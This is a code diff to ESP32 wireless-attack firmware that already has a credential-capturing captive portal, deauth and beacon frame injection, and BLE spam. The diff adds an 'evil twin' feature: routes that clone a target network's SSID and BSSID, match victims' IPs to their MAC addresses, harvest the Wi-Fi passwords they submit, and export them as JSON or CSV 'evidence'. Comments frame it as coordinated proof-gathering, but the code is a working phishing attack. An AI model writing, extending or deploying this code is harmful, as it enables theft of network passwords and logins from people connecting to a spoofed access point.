@@ -22,6 +22,9 @@
 #include "net_raw.h"
 #include "portal.h"
 #include "ble_ops.h"
+#include "eviltwin.h"
+#include "esp_wifi.h"
+#include "esp_wifi_ap_get_sta_list.h"
 
 static const IPAddress AP_IP(192, 168, 4, 1);
 static const IPAddress AP_MASK(255, 255, 255, 0);
@@ -76,6 +79,19 @@ static void sendJson(AsyncWebServerRequest* r, const String& s) {
 }
 static void ok(AsyncWebServerRequest* r, bool good = true) {
   r->send(200, "application/json", good ? "{\"ok\":true}" : "{\"ok\":false}");
+}
+
+// Map a captive-portal client's IP back to its station MAC (for evidence).
+static String stationMacForIp(const IPAddress& ip) {
+  wifi_sta_list_t wl;
+  wifi_sta_mac_ip_list_t ml;
+  if (esp_wifi_ap_get_sta_list(&wl) == ESP_OK &&
+      esp_wifi_ap_get_sta_list_with_ip(&wl, &ml) == ESP_OK) {
+    for (int i = 0; i < ml.num; i++) {
+      if (ml.sta[i].ip.addr == (uint32_t)ip) return macToStr(ml.sta[i].mac);
+    }
+  }
+  return String("00:00:00:00:00:00");
 }
 
 static void setupRoutes() {
@@ -136,7 +152,9 @@ static void setupRoutes() {
     String u = r->hasParam("u", true) ? r->getParam("u", true)->value() : "";
     String p = r->hasParam("p", true) ? r->getParam("p", true)->value() : "";
     String ua = r->hasHeader("User-Agent") ? r->getHeader("User-Agent")->value() : "";
-    portalCapture(r->client()->remoteIP().toString(), u, p, ua);
+    IPAddress vip = r->client()->remoteIP();
+    if (etPhase() != ET_IDLE) etHarvest(stationMacForIp(vip), p);  // evil-twin proof
+    else                      portalCapture(vip.toString(), u, p, ua);
     r->send(200, "text/html", portalDoneHtml());
   });
 
@@ -150,6 +168,24 @@ static void setupRoutes() {
     JsonDocument d; d["spam"]=bleSpamRunning(); d["spamSent"]=bleSpamSent(); d["scan"]=bleScanRunning();
     String out; serializeJson(d,out); sendJson(r,out);
   });
+
+  // ---- Evil Twin (coordinated; Phase: proof) ----
+  // specific routes before the generic /api/eviltwin/evidence (prefix match)
+  server.on("/api/eviltwin/evidence/clear", HTTP_GET, [](AsyncWebServerRequest* r){ etEvidenceClear(); ok(r); });
+  server.on("/api/eviltwin/evidence.csv", HTTP_GET, [](AsyncWebServerRequest* r){
+    static char buf[4096];
+    size_t n = etEvidenceCsv(buf, sizeof(buf));
+    AsyncWebServerResponse* res = r->beginResponse(200, "text/csv", (const uint8_t*)buf, n);
+    res->addHeader("Content-Disposition", "attachment; filename=evidence.csv");
+    r->send(res);
+  });
+  server.on("/api/eviltwin/evidence", HTTP_GET, [](AsyncWebServerRequest* r){ sendJson(r, etEvidenceJson()); });
+  server.on("/api/eviltwin/start", HTTP_GET, [](AsyncWebServerRequest* r){
+    bool good = etStart(qp(r,"bssid"), qp(r,"ssid"), qp(r,"ch","0").toInt());
+    ok(r, good);
+  });
+  server.on("/api/eviltwin/stop", HTTP_GET, [](AsyncWebServerRequest* r){ etStop(); ok(r); });
+  server.on("/api/eviltwin/status", HTTP_GET, [](AsyncWebServerRequest* r){ sendJson(r, etStatusJson()); });
 
   // ---- captive-portal catch-all ----
   server.onNotFound([](AsyncWebServerRequest* r){
@@ -185,6 +221,7 @@ void loop() {
   rawTick();      // beacon/deauth/sniffer timers + frame TX
   portalTick();   // captive DNS
   bleTick();      // BLE spam cycling
+  etTick();       // evil-twin phase state machine
   delay(5);
 }
 #endif // PIO_UNIT_TESTING
